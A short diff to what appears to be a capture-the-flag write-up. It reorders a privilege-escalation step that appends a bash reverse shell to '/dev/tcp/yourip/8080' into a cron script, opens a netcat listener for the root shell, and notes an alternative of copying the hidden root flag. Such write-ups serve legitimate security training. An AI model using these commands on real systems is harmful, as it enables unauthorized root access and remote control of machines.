@@ -48,10 +48,11 @@ move to directory
 
 `echo "bash -i >& /dev/tcp/yourip/8080 0>&1" >> .mysecretcronjob.sh` 
 
+`nc -lnvp 8080`
+
+`and you got a root shell (root.txt is hidden use ls -al to see it)`
+
 **Or** 
 
 `cat /root/.root.txt > /home/boring/root.txt`
 
-`nc -lnvp 8080`
-
-`and you got a root shell (root.txt is hidden use ls -al)`
